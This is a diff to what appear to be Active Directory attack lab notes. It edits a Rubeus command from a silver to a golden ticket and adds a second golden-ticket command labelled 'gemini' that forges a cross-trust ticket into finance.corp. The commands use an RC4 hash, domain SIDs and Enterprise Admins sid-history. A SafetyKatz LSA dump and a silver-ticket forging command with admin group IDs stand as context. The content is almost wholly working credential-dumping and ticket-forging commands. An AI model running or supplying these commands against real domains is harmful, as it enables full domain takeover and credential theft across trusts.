@@ -97,8 +97,15 @@ SafetyKatz.exe -Command '"lsadump::lsa /patch"'
 
 
 ```powershell
-.\Loader.exe -path .\Rubeus.exe -args evasive-silver /service:krbtgt/tech.corp /rc4:837402eafa59aa1cc1155ed08f112df3 /sid:S-1-5-21-1600556212-896947471-994435180 /sids:S-1-5-21-3132463012-610816204-3671931044-519 /ldap /user:techadmin /nowrap
+.\Loader.exe -path .\Rubeus.exe -args evasive-golden /service:krbtgt/tech.corp /rc4:837402eafa59aa1cc1155ed08f112df3 /sid:S-1-5-21-1600556212-896947471-994435180 /sids:S-1-5-21-3132463012-610816204-3671931044-519 /ldap /user:techadmin /nowrap
 ```
+
+gemini
+```powershell
+.\Loader.exe -path .\Rubeus.exe -args evasive-golden /user:techadmin /domain:tech.corp /sid:S-1-5-21-1600556212-896947471-994435180 /rc4:837402eafa59aa1cc1155ed08f112df3 /service:krbtgt/finance.corp /ldap /target:finance.corp /ticket:trust_tgt.kirbi
+```
+
+
 
 ```powershell
 .\Rubeus.exe evasive-silver /service:krbtgt/finance.corp /rc4:837402eafa59aa1cc1155ed08f112df3 /sid:S-1-5-21-3132463012-610816204-3671931044 /user:FINANCE$ /domain:finance.corp /id:500 /groups:512,519,544,513 /nowrap /domain:finance.corp
